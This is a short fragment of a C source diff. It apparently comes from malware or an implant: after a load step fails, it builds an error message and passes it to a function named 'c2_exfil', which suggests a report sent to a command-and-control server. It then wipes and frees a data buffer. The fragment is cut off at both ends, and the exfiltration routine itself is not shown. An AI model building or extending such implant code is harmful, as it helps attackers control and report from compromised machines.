+        int n = snprintf(msg, sizeof(msg), "[!] %s failed\n", type);
+        c2_exfil("LOAD_OUT", msg, n);
+    }
+
+    memset(data, 0, data_size);
+    free(data);
+}
+
+#endif
